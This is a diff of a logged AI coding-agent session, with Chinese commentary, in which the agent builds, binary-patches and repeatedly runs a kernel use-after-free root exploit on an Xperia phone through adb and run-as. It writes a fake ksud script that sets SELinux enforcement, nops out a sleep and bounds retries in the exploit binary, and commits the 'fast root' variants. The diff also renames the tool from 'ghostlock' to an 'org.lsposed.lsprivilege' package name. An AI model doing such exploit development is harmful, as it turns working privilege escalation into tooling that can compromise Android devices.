-> - Ran `LIBDIR=$(adb shell dumpsys package com.ghostlock.app | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r'); adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 \"$LIBDIR/arm64/libghostlock_v3.so\" 2>&1'" | tee runlogs/xperia_v3_repro.log`
+> - Ran `LIBDIR=$(adb shell dumpsys package org.lsposed.lsprivilege | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r'); adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 \"$LIBDIR/arm64/liblsprivilege_v3.so\" 2>&1'" | tee runlogs/xperia_v3_repro.log`
 >
 > </details>
 </details>
 
 > kernelSU闪了一下越狱模式就立刻重启卡logo了
-> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/ghostlock-app/build.gradle.kts)
+> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/lsprivilege-app/build.gradle.kts)
 
 <details><summary>8 previous messages</summary>
 
@@ -3479,7 +3479,7 @@ one-shot 测试在 `consumer thread running` 后进入 UAF 竞争窗口并重启
 >
 > - Ran `adb devices -l`
 > - Ran `adb wait-for-device; adb shell 'while [ "$(getprop sys.boot_completed)" != 1 ]; do sleep 1; done; echo boot=1; uptime; cat /sys/fs/selinux/enforce 2>/dev/null; cat /proc/modules 2>/dev/null | grep -i kernelsu || true'`
-> - Ran `git status --short && rg -n "DISABLE_MODULES|KernelSU|kernelsu|late-load|root script|policy fixup" app/src . --glob '!app/build/**' --glob '!runlogs/**' --glob '!ghostlock*'`
+> - Ran `git status --short && rg -n "DISABLE_MODULES|KernelSU|kernelsu|late-load|root script|policy fixup" app/src . --glob '!app/build/**' --glob '!runlogs/**' --glob '!lsprivilege*'`
 > - Ran `git log --oneline --decorate -8 && sed -n '480,670p' src/core/main.c && sed -n '800,875p' src/core/main.c && sed -n '1220,1320p' src/core/main.c`
 >
 > </details>
@@ -3489,25 +3489,25 @@ one-shot 测试在 `consumer thread running` 后进入 UAF 竞争窗口并重启
 > <details><summary>Ran 5 commands</summary>
 >
 > - Ran `adb devices -l`
-> - Ran `adb shell 'echo boot=$(getprop sys.boot_completed) ce=$(getprop sys.user.0.ce_available) uptime=$(cut -d" " -f1 /proc/uptime); cat /sys/fs/selinux/enforce 2>/dev/null || true' && adb shell dumpsys package com.ghostlock.app | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1`
-> - Ran `adb wait-for-device && adb shell 'echo boot=$(getprop sys.boot_completed) ce=$(getprop sys.user.0.ce_available); dumpsys package com.ghostlock.app | sed -n "s/^[[:space:]]*legacyNativeLibraryDir=//p" | head -1'`
+> - Ran `adb shell 'echo boot=$(getprop sys.boot_completed) ce=$(getprop sys.user.0.ce_available) uptime=$(cut -d" " -f1 /proc/uptime); cat /sys/fs/selinux/enforce 2>/dev/null || true' && adb shell dumpsys package org.lsposed.lsprivilege | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1`
+> - Ran `adb wait-for-device && adb shell 'echo boot=$(getprop sys.boot_completed) ce=$(getprop sys.user.0.ce_available); dumpsys package org.lsposed.lsprivilege | sed -n "s/^[[:space:]]*legacyNativeLibraryDir=//p" | head -1'`
 > - Ran `set -o pipefail
-> LIBDIR=$(adb shell dumpsys package com.ghostlock.app | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r')
-> adb shell "run-as com.ghostlock.app sh -c 'cat > files/ksud <<\"EOF\"
+> LIBDIR=$(adb shell dumpsys package org.lsposed.lsprivilege | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r')
+> adb shell "run-as org.lsposed.lsprivilege sh -c 'cat > files/ksud <<\"EOF\"
 > #!/system/bin/sh
 > echo \"[*] isolated loader: KernelSU intentionally skipped\"
 > echo 1 > /sys/fs/selinux/enforce 2>/dev/null
 > exit 1
 > EOF
 > chmod 755 files/ksud
-> rm -f files/.ghostlock_ksu.log
-> cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 \"$LIBDIR/arm64/libghostlock_v3.so\" 2>&1'" | tee runlogs/xperia_v3_no_ksu.log`
+> rm -f files/.lsprivilege_ksu.log
+> cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 \"$LIBDIR/arm64/liblsprivilege_v3.so\" 2>&1'" | tee runlogs/xperia_v3_no_ksu.log`
 > - Ran `python3 - <<'PY'
 > from pathlib import Path
-> Path('/tmp/ghostlock-fake-ksud').write_text('#!/system/bin/sh\necho "[*] isolated loader: KernelSU intentionally skipped"\necho 1 > /sys/fs/selinux/enforce 2>/dev/null\nexit 1\n')
+> Path('/tmp/lsprivilege-fake-ksud').write_text('#!/system/bin/sh\necho "[*] isolated loader: KernelSU intentionally skipped"\necho 1 > /sys/fs/selinux/enforce 2>/dev/null\nexit 1\n')
 > PY
-> adb push /tmp/ghostlock-fake-ksud /data/local/tmp/ghostlock-fake-ksud >/dev/null
-> adb shell 'chmod 644 /data/local/tmp/ghostlock-fake-ksud; run-as com.ghostlock.app cp /data/local/tmp/ghostlock-fake-ksud files/ksud; run-as com.ghostlock.app chmod 755 files/ksud; run-as com.ghostlock.app ls -l files/ksud; run-as com.ghostlock.app head -4 files/ksud'`
+> adb push /tmp/lsprivilege-fake-ksud /data/local/tmp/lsprivilege-fake-ksud >/dev/null
+> adb shell 'chmod 644 /data/local/tmp/lsprivilege-fake-ksud; run-as org.lsposed.lsprivilege cp /data/local/tmp/lsprivilege-fake-ksud files/ksud; run-as org.lsposed.lsprivilege chmod 755 files/ksud; run-as org.lsposed.lsprivilege ls -l files/ksud; run-as org.lsposed.lsprivilege head -4 files/ksud'`
 >
 > </details>
 >
@@ -3516,8 +3516,8 @@ one-shot 测试在 `consumer thread running` 后进入 UAF 竞争窗口并重启
 > <details><summary>Ran 5 commands</summary>
 >
 > - Ran `set -o pipefail
-> LIBDIR=$(adb shell dumpsys package com.ghostlock.app | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r')
-> adb shell "run-as com.ghostlock.app sh -c 'rm -f files/.ghostlock_ksu.log; cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 \"$LIBDIR/arm64/libghostlock_v3.so\" 2>&1'" | tee runlogs/xperia_v3_no_ksu.log`
+> LIBDIR=$(adb shell dumpsys package org.lsposed.lsprivilege | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r')
+> adb shell "run-as org.lsposed.lsprivilege sh -c 'rm -f files/.lsprivilege_ksu.log; cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 \"$LIBDIR/arm64/liblsprivilege_v3.so\" 2>&1'" | tee runlogs/xperia_v3_no_ksu.log`
 > - Ran `adb shell 'echo boot=$(getprop sys.boot_completed); service check package; uptime' && adb devices -l`
 > - Ran `for i in $(seq 1 40); do if adb shell service check package 2>/dev/null | grep -q found; then adb shell 'service check package; getprop sys.boot_completed; uptime'; exit 0; fi; sleep 1; done; adb shell 'service check package; getprop sys.boot_completed; uptime'; exit 1`
 > - Ran `for i in $(seq 1 40); do OUT=$(adb shell service check package 2>/dev/null); if [ "$OUT" = "Service package: found" ]; then echo "$OUT"; adb shell 'getprop sys.boot_completed; uptime'; exit 0; fi; sleep 1; done; adb shell 'service check package; getprop sys.boot_completed; uptime'; exit 1`
@@ -3529,7 +3529,7 @@ one-shot 测试在 `consumer thread running` 后进入 UAF 竞争窗口并重启
 设备因中止 W1 后的残留状态再次自动重启，目前系统已启动，但 CE 存储未解锁。请解锁手机；随后我会自动运行已隔离 KernelSU 加载的 V3 测试。
 
 > 已解锁
-> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/ghostlock-app/build.gradle.kts)
+> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/lsprivilege-app/build.gradle.kts)
 
 <details><summary>4 previous messages</summary>
 
@@ -3539,11 +3539,11 @@ one-shot 测试在 `consumer thread running` 后进入 UAF 竞争窗口并重启
 >
 > - Ran `adb wait-for-device
 > for i in $(seq 1 20); do CE=$(adb shell getprop sys.user.0.ce_available 2>/dev/null | tr -d '\r'); [ "$CE" = true ] && break; sleep 1; done
-> LIBDIR=$(adb shell dumpsys package com.ghostlock.app | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r')
-> adb shell "echo ce=\$(getprop sys.user.0.ce_available); run-as com.ghostlock.app ls -l files/ksud; run-as com.ghostlock.app head -4 files/ksud; echo libdir=$LIBDIR"`
+> LIBDIR=$(adb shell dumpsys package org.lsposed.lsprivilege | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r')
+> adb shell "echo ce=\$(getprop sys.user.0.ce_available); run-as org.lsposed.lsprivilege ls -l files/ksud; run-as org.lsposed.lsprivilege head -4 files/ksud; echo libdir=$LIBDIR"`
 > - Ran `set -o pipefail
-> LIBDIR=$(adb shell dumpsys package com.ghostlock.app | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r')
-> adb shell "run-as com.ghostlock.app sh -c 'rm -f files/.ghostlock_ksu.log; cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 \"$LIBDIR/arm64/libghostlock_v3.so\" 2>&1'" | tee runlogs/xperia_v3_no_ksu.log`
+> LIBDIR=$(adb shell dumpsys package org.lsposed.lsprivilege | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r')
+> adb shell "run-as org.lsposed.lsprivilege sh -c 'rm -f files/.lsprivilege_ksu.log; cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 \"$LIBDIR/arm64/liblsprivilege_v3.so\" 2>&1'" | tee runlogs/xperia_v3_no_ksu.log`
 > - Ran `adb devices -l; adb shell 'uptime; getprop sys.boot_completed; service check package' 2>&1 || true`
 >
 > </details>
@@ -3578,7 +3578,7 @@ one-shot 测试在 `consumer thread running` 后进入 UAF 竞争窗口并重启
 >
 > - Ran `adb wait-for-device
 > for i in $(seq 1 20); do CE=$(adb shell getprop sys.user.0.ce_available 2>/dev/null | tr -d '\r'); [ "$CE" = true ] && break; sleep 1; done
-> adb shell 'echo ce=$(getprop sys.user.0.ce_available) uptime=$(cut -d" " -f1 /proc/uptime); run-as com.ghostlock.app sh -c "echo ---ksu-log---; cat files/.ghostlock_ksu.log 2>&1; echo ---root-script---; sed -n 1,180p files/.ghostlock_root.sh 2>&1; echo ---files---; ls -la files | tail -20"'`
+> adb shell 'echo ce=$(getprop sys.user.0.ce_available) uptime=$(cut -d" " -f1 /proc/uptime); run-as org.lsposed.lsprivilege sh -c "echo ---ksu-log---; cat files/.lsprivilege_ksu.log 2>&1; echo ---root-script---; sed -n 1,180p files/.lsprivilege_root.sh 2>&1; echo ---files---; ls -la files | tail -20"'`
 >
 > <details><summary>Explored 2 files, a search</summary>
 >
@@ -3600,17 +3600,17 @@ one-shot 测试在 `consumer thread running` 后进入 UAF 竞争窗口并重启
 >
 > - Ran `sed -n '350,440p' src/core/main.c; sed -n '620,740p' src/core/util.c; git diff 7c63bb9 -- src/core/main.c src/core/fops.c src/core/util.c | head -240`
 >
-> - Ran `file 'ghostlock 4' ghostlock 2>/dev/null; shasum -a 256 'ghostlock 4' ghostlock 2>/dev/null; sed -n '1,180p' Makefile; git status --short`
+> - Ran `file 'lsprivilege 4' lsprivilege 2>/dev/null; shasum -a 256 'lsprivilege 4' lsprivilege 2>/dev/null; sed -n '1,180p' Makefile; git status --short`
 >
-> - Ran `for f in 'ghostlock 2' 'ghostlock 3' 'ghostlock 4' 'ghostlock 5' 'ghostlock 6' 'ghostlock 7' 'ghostlock 8'; do echo "$f $(stat -f '%Sm %z' -t '%Y-%m-%d %H:%M:%S' "$f")"; strings "$f" | rg -m1 '5.15 W1 phase|resident multicast|isolated|root script start|pselect consumer'; done`
+> - Ran `for f in 'lsprivilege 2' 'lsprivilege 3' 'lsprivilege 4' 'lsprivilege 5' 'lsprivilege 6' 'lsprivilege 7' 'lsprivilege 8'; do echo "$f $(stat -f '%Sm %z' -t '%Y-%m-%d %H:%M:%S' "$f")"; strings "$f" | rg -m1 '5.15 W1 phase|resident multicast|isolated|root script start|pselect consumer'; done`
 >
 > - Ran `git branch -avv; git reflog --all --date=iso | head -40; git show --stat --oneline 13f425f; git diff 7c63bb9..13f425f -- src/core | --stat`
 >
 > </details>
 >
-> 日志给出了关键线索：`.ghostlock_ksu.log` 根本没有创建，说明 W2 得到 uid 0 后，root 子进程没有及时执行脚本；SELinux 因而持续 permissive。约几十秒后 crash buffer 记录 `init SIGABRT`，与系统因不安全状态触发重启吻合。
+> 日志给出了关键线索：`.lsprivilege_ksu.log` 根本没有创建，说明 W2 得到 uid 0 后，root 子进程没有及时执行脚本；SELinux 因而持续 permissive。约几十秒后 crash buffer 记录 `init SIGABRT`，与系统因不安全状态触发重启吻合。
 >
-> 我会制作 V4：W2 验证成功后立即启动 root 阶段，并新增真正的 `GHOSTLOCK_SKIP_KSU=1` 路径，第一条动作就是恢复 enforcing。先验证系统能否稳定保持在线，再接回 KernelSU。
+> 我会制作 V4：W2 验证成功后立即启动 root 阶段，并新增真正的 `LSPRIVILEGE_SKIP_KSU=1` 路径，第一条动作就是恢复 enforcing。先验证系统能否稳定保持在线，再接回 KernelSU。
 >
 > <details><summary>Edited a file, ran 7 commands</summary>
 >
@@ -3618,40 +3618,40 @@ one-shot 测试在 `consumer thread running` 后进入 UAF 竞争窗口并重启
 > - Ran `ls -d "$HOME/Library/Android/sdk/ndk"/* 2>/dev/null | tail -3; git diff --check; git diff -- src/core/main.c`
 > - Ran `NDK="$HOME/Library/Android/sdk/ndk/30.0.16248370"; ls "$NDK/toolchains/llvm/prebuilt"; find "$NDK/toolchains/llvm/prebuilt" -path '*bin/aarch64-linux-android35-clang' -maxdepth 4 -print`
 > - Ran `CC="$HOME/Library/Android/sdk/ndk/30.0.16248370/toolchains/llvm/prebuilt/darwin-x86_64/bin/aarch64-linux-android35-clang"
-> "$CC" -O2 -flto -Wall -Wno-unused-parameter -Wno-sign-compare -Wno-unused-function -Isrc/core -Isrc/kernels -DTARGET_CONFIG_H='"target.h"' -fPIE -pie -pthread -flto src/core/main.c src/core/offsets_json.c src/core/util.c src/core/fops.c -o /tmp/ghostlock_v4
-> file /tmp/ghostlock_v4
-> shasum -a 256 /tmp/ghostlock_v4
-> strings /tmp/ghostlock_v4 | rg 'isolated mode|leaving SELinux'`
-> - Ran `adb push /tmp/ghostlock_v4 /data/local/tmp/ghostlock_v4 >/dev/null
-> adb shell 'chmod 644 /data/local/tmp/ghostlock_v4; run-as com.ghostlock.app cp /data/local/tmp/ghostlock_v4 files/ghostlock_v4; run-as com.ghostlock.app chmod 755 files/ghostlock_v4; run-as com.ghostlock.app rm -f files/.ghostlock_ksu.log; run-as com.ghostlock.app ls -l files/ghostlock_v4'`
+> "$CC" -O2 -flto -Wall -Wno-unused-parameter -Wno-sign-compare -Wno-unused-function -Isrc/core -Isrc/kernels -DTARGET_CONFIG_H='"target.h"' -fPIE -pie -pthread -flto src/core/main.c src/core/offsets_json.c src/core/util.c src/core/fops.c -o /tmp/lsprivilege_v4
+> file /tmp/lsprivilege_v4
+> shasum -a 256 /tmp/lsprivilege_v4
+> strings /tmp/lsprivilege_v4 | rg 'isolated mode|leaving SELinux'`
+> - Ran `adb push /tmp/lsprivilege_v4 /data/local/tmp/lsprivilege_v4 >/dev/null
+> adb shell 'chmod 644 /data/local/tmp/lsprivilege_v4; run-as org.lsposed.lsprivilege cp /data/local/tmp/lsprivilege_v4 files/lsprivilege_v4; run-as org.lsposed.lsprivilege chmod 755 files/lsprivilege_v4; run-as org.lsposed.lsprivilege rm -f files/.lsprivilege_ksu.log; run-as org.lsposed.lsprivilege ls -l files/lsprivilege_v4'`
 > - Ran `set -o pipefail
-> adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 GHOSTLOCK_SKIP_KSU=1 ./ghostlock_v4 2>&1'" | tee runlogs/xperia_v4_isolated.log`
+> adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 LSPRIVILEGE_SKIP_KSU=1 ./lsprivilege_v4 2>&1'" | tee runlogs/xperia_v4_isolated.log`
 > - Ran `find . -path '*5.15.189*' -o -name offsets.h | sort | tail -30; git show 13f425f:src/kernels/5.15.189-android13-8-00016-g51bba4309aac-ab14546557/offsets.h | head -80`
 > - Ran `git diff 7c63bb9..13f425f -- src/kernels/offsets.h src/core/common.h src/core/fops.c src/core/main.c | sed -n '1,360p'`
 >
 > </details>
 >
-> 为保持“第一次成功版本”的竞态参数，我不会用后来 resident 分支的源码替换它。V4 将直接基于已成功的 `ghostlock 4` 二进制，只移除 W2 成功后启动 root 子进程前的 2 秒延迟；私有假 `ksud` 继续负责恢复 enforcing。这样只改变已定位到的收尾时序。
+> 为保持“第一次成功版本”的竞态参数，我不会用后来 resident 分支的源码替换它。V4 将直接基于已成功的 `lsprivilege 4` 二进制，只移除 W2 成功后启动 root 子进程前的 2 秒延迟；私有假 `ksud` 继续负责恢复 enforcing。这样只改变已定位到的收尾时序。
 >
 > <details><summary>Created a file, edited a file, explored a file, a list, ran 6 commands</summary>
 >
-> - Ran `OBJDUMP="$HOME/Library/Android/sdk/ndk/30.0.16248370/toolchains/llvm/prebuilt/darwin-x86_64/bin/llvm-objdump"; NM="$HOME/Library/Android/sdk/ndk/30.0.16248370/toolchains/llvm/prebuilt/darwin-x86_64/bin/llvm-nm"; "$NM" -n 'ghostlock 4' | rg ' run_exploit$| sleep$| child_main$'; "$OBJDUMP" -d --no-show-raw-insn 'ghostlock 4' | rg -n -B5 -A8 'bl.*<sleep@plt>'`
+> - Ran `OBJDUMP="$HOME/Library/Android/sdk/ndk/30.0.16248370/toolchains/llvm/prebuilt/darwin-x86_64/bin/llvm-objdump"; NM="$HOME/Library/Android/sdk/ndk/30.0.16248370/toolchains/llvm/prebuilt/darwin-x86_64/bin/llvm-nm"; "$NM" -n 'lsprivilege 4' | rg ' run_exploit$| sleep$| child_main$'; "$OBJDUMP" -d --no-show-raw-insn 'lsprivilege 4' | rg -n -B5 -A8 'bl.*<sleep@plt>'`
 >
-> - Ran `READELF="$HOME/Library/Android/sdk/ndk/30.0.16248370/toolchains/llvm/prebuilt/darwin-x86_64/bin/llvm-readelf"; "$READELF" -l 'ghostlock 4' | sed -n '1,90p'; "$HOME/Library/Android/sdk/ndk/30.0.16248370/toolchains/llvm/prebuilt/darwin-x86_64/bin/llvm-objdump" -d --start-address=0xe4d0 --stop-address=0xe4f0 'ghostlock 4'`
+> - Ran `READELF="$HOME/Library/Android/sdk/ndk/30.0.16248370/toolchains/llvm/prebuilt/darwin-x86_64/bin/llvm-readelf"; "$READELF" -l 'lsprivilege 4' | sed -n '1,90p'; "$HOME/Library/Android/sdk/ndk/30.0.16248370/toolchains/llvm/prebuilt/darwin-x86_64/bin/llvm-objdump" -d --start-address=0xe4d0 --stop-address=0xe4f0 'lsprivilege 4'`
 >
 > - Ran `python3 - <<'PY'
 > from pathlib import Path
-> src=Path('ghostlock 4').read_bytes()
+> src=Path('lsprivilege 4').read_bytes()
 > off=0xe4e4-0x4000
 > assert src[off:off+4] == bytes.fromhex('17130094'), src[off:off+4].hex()
 > out=bytearray(src)
 > out[off:off+4]=bytes.fromhex('1f2003d5')
-> Path('/tmp/ghostlock_v4_fastroot').write_bytes(out)
+> Path('/tmp/lsprivilege_v4_fastroot').write_bytes(out)
 > print(hex(off), src[off:off+4].hex(), out[off:off+4].hex())
 > PY
-> chmod 755 /tmp/ghostlock_v4_fastroot
-> shasum -a 256 /tmp/ghostlock_v4_fastroot
-> "$HOME/Library/Android/sdk/ndk/30.0.16248370/toolchains/llvm/prebuilt/darwin-x86_64/bin/llvm-objdump" -d --start-address=0xe4dc --stop-address=0xe4ec /tmp/ghostlock_v4_fastroot`
+> chmod 755 /tmp/lsprivilege_v4_fastroot
+> shasum -a 256 /tmp/lsprivilege_v4_fastroot
+> "$HOME/Library/Android/sdk/ndk/30.0.16248370/toolchains/llvm/prebuilt/darwin-x86_64/bin/llvm-objdump" -d --start-address=0xe4dc --stop-address=0xe4ec /tmp/lsprivilege_v4_fastroot`
 >
 > <details><summary>Explored a file, a list</summary>
 >
@@ -3667,16 +3667,16 @@ one-shot 测试在 `consumer thread running` 后进入 UAF 竞争窗口并重启
 > - Wrote `./repro/xperia-first-success/README.md` (+7 -0)
 > - Wrote `./tools/patch_xperia_fast_root.py` (+36 -0)
 >
-> - Ran `cp /tmp/ghostlock_v4_fastroot repro/xperia-first-success/ghostlock-v4-fastroot
-> chmod 755 repro/xperia-first-success/ghostlock-v4-fastroot tools/patch_xperia_fast_root.py
-> python3 tools/patch_xperia_fast_root.py 'ghostlock 4' /tmp/ghostlock-v4-verify
-> cmp /tmp/ghostlock-v4-verify repro/xperia-first-success/ghostlock-v4-fastroot
-> git add repro/xperia-first-success/README.md repro/xperia-first-success/ghostlock-v4-fastroot tools/patch_xperia_fast_root.py
+> - Ran `cp /tmp/lsprivilege_v4_fastroot repro/xperia-first-success/lsprivilege-v4-fastroot
+> chmod 755 repro/xperia-first-success/lsprivilege-v4-fastroot tools/patch_xperia_fast_root.py
+> python3 tools/patch_xperia_fast_root.py 'lsprivilege 4' /tmp/lsprivilege-v4-verify
+> cmp /tmp/lsprivilege-v4-verify repro/xperia-first-success/lsprivilege-v4-fastroot
+> git add repro/xperia-first-success/README.md repro/xperia-first-success/lsprivilege-v4-fastroot tools/patch_xperia_fast_root.py
 > git commit -m 'Preserve fast root dispatch Xperia experiment'
 > git status --short`
 >
-> - Ran `adb push repro/xperia-first-success/ghostlock-v4-fastroot /data/local/tmp/ghostlock-v4-fastroot >/dev/null
-> adb shell 'chmod 644 /data/local/tmp/ghostlock-v4-fastroot; run-as com.ghostlock.app cp /data/local/tmp/ghostlock-v4-fastroot files/ghostlock-v4-fastroot; run-as com.ghostlock.app chmod 755 files/ghostlock-v4-fastroot; run-as com.ghostlock.app rm -f files/.ghostlock_ksu.log; run-as com.ghostlock.app ls -l files/ghostlock-v4-fastroot files/ksud'`
+> - Ran `adb push repro/xperia-first-success/lsprivilege-v4-fastroot /data/local/tmp/lsprivilege-v4-fastroot >/dev/null
+> adb shell 'chmod 644 /data/local/tmp/lsprivilege-v4-fastroot; run-as org.lsposed.lsprivilege cp /data/local/tmp/lsprivilege-v4-fastroot files/lsprivilege-v4-fastroot; run-as org.lsposed.lsprivilege chmod 755 files/lsprivilege-v4-fastroot; run-as org.lsposed.lsprivilege rm -f files/.lsprivilege_ksu.log; run-as org.lsposed.lsprivilege ls -l files/lsprivilege-v4-fastroot files/ksud'`
 >
 > </details>
 >
@@ -3685,7 +3685,7 @@ one-shot 测试在 `consumer thread running` 后进入 UAF 竞争窗口并重启
 > <details><summary>Ran a command</summary>
 >
 > - Ran `set -o pipefail
-> adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 ./ghostlock-v4-fastroot 2>&1'" | tee runlogs/xperia_v4_fastroot_isolated.log`
+> adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 ./lsprivilege-v4-fastroot 2>&1'" | tee runlogs/xperia_v4_fastroot_isolated.log`
 >
 > </details>
 >
@@ -3693,26 +3693,26 @@ one-shot 测试在 `consumer thread running` 后进入 UAF 竞争窗口并重启
 >
 > <details><summary>Edited 2 files, ran 4 commands</summary>
 >
-> - Ran `OBJDUMP="$HOME/Library/Android/sdk/ndk/30.0.16248370/toolchains/llvm/prebuilt/darwin-x86_64/bin/llvm-objdump"; "$OBJDUMP" -d --no-show-raw-insn --start-address=0xcb20 --stop-address=0xf080 'ghostlock 4' | rg -n -B8 -A10 'mov\s+w[0-9]+, #0xf|retry_write_stage'`
+> - Ran `OBJDUMP="$HOME/Library/Android/sdk/ndk/30.0.16248370/toolchains/llvm/prebuilt/darwin-x86_64/bin/llvm-objdump"; "$OBJDUMP" -d --no-show-raw-insn --start-address=0xcb20 --stop-address=0xf080 'lsprivilege 4' | rg -n -B8 -A10 'mov\s+w[0-9]+, #0xf|retry_write_stage'`
 > - Wrote `./repro/xperia-first-success/README.md` (+4 -0)
 > - Wrote `./tools/patch_xperia_fast_root.py` (+18 -6)
 > - Ran `python3 - <<'PY'
 > from pathlib import Path
 > import hashlib
-> p=bytearray(Path('/tmp/ghostlock_v4_fastroot').read_bytes())
+> p=bytearray(Path('/tmp/lsprivilege_v4_fastroot').read_bytes())
 > o=0x9c50
 > print(p[o:o+4].hex())
 > assert p[o:o+4] == bytes.fromhex('e3018052')
 > p[o:o+4]=bytes.fromhex('43008052')
-> Path('/tmp/ghostlock_v5_bounded').write_bytes(p)
+> Path('/tmp/lsprivilege_v5_bounded').write_bytes(p)
 > print(hashlib.sha256(p).hexdigest())
 > PY`
 > - Wrote `./tools/patch_xperia_fast_root.py` (+1 -1)
-> - Ran `python3 tools/patch_xperia_fast_root.py 'ghostlock 4' /tmp/ghostlock-v5-verify --bounded-w1
-> cmp /tmp/ghostlock-v5-verify /tmp/ghostlock_v5_bounded
-> cp /tmp/ghostlock_v5_bounded repro/xperia-first-success/ghostlock-v5-bounded-w1
-> chmod 755 repro/xperia-first-success/ghostlock-v5-bounded-w1
-> git add tools/patch_xperia_fast_root.py repro/xperia-first-success/README.md repro/xperia-first-success/ghostlock-v5-bounded-w1
+> - Ran `python3 tools/patch_xperia_fast_root.py 'lsprivilege 4' /tmp/lsprivilege-v5-verify --bounded-w1
+> cmp /tmp/lsprivilege-v5-verify /tmp/lsprivilege_v5_bounded
+> cp /tmp/lsprivilege_v5_bounded repro/xperia-first-success/lsprivilege-v5-bounded-w1
+> chmod 755 repro/xperia-first-success/lsprivilege-v5-bounded-w1
+> git add tools/patch_xperia_fast_root.py repro/xperia-first-success/README.md repro/xperia-first-success/lsprivilege-v5-bounded-w1
 > git commit -m 'Bound Xperia W1 retries to reduce stale futex buildup'
 > git status --short
 > adb devices -l`
@@ -3724,10 +3724,10 @@ one-shot 测试在 `consumer thread running` 后进入 UAF 竞争窗口并重启
 >
 > <details><summary>Ran 4 commands</summary>
 >
-> - Ran `adb push repro/xperia-first-success/ghostlock-v5-bounded-w1 /data/local/tmp/ghostlock-v5-bounded-w1 >/dev/null
-> adb shell 'chmod 644 /data/local/tmp/ghostlock-v5-bounded-w1; run-as com.ghostlock.app cp /data/local/tmp/ghostlock-v5-bounded-w1 files/ghostlock-v5-bounded-w1; run-as com.ghostlock.app chmod 755 files/ghostlock-v5-bounded-w1; while [ ${UPTIME%%.*} -lt 70 ]; do UPTIME=$(cut -d" " -f1 /proc/uptime); sleep 2; done; echo uptime=$(cut -d" " -f1 /proc/uptime)'`
-> - Ran `adb shell 'sleep 6; echo uptime=$(cut -d" " -f1 /proc/uptime); run-as com.ghostlock.app ls -l files/ghostlock-v5-bounded-w1 files/ksud'`
-> - Ran `adb shell 'for i in $(seq 1 50); do run-as com.ghostlock.app test -f files/.ghostlock_ksu.log && { run-as com.ghostlock.app cat files/.ghostlock_ksu.log; exit 0; }; sleep 0.1; done; echo no-log'`
+> - Ran `adb push repro/xperia-first-success/lsprivilege-v5-bounded-w1 /data/local/tmp/lsprivilege-v5-bounded-w1 >/dev/null
+> adb shell 'chmod 644 /data/local/tmp/lsprivilege-v5-bounded-w1; run-as org.lsposed.lsprivilege cp /data/local/tmp/lsprivilege-v5-bounded-w1 files/lsprivilege-v5-bounded-w1; run-as org.lsposed.lsprivilege chmod 755 files/lsprivilege-v5-bounded-w1; while [ ${UPTIME%%.*} -lt 70 ]; do UPTIME=$(cut -d" " -f1 /proc/uptime); sleep 2; done; echo uptime=$(cut -d" " -f1 /proc/uptime)'`
+> - Ran `adb shell 'sleep 6; echo uptime=$(cut -d" " -f1 /proc/uptime); run-as org.lsposed.lsprivilege ls -l files/lsprivilege-v5-bounded-w1 files/ksud'`
+> - Ran `adb shell 'for i in $(seq 1 50); do run-as org.lsposed.lsprivilege test -f files/.lsprivilege_ksu.log && { run-as org.lsposed.lsprivilege cat files/.lsprivilege_ksu.log; exit 0; }; sleep 0.1; done; echo no-log'`
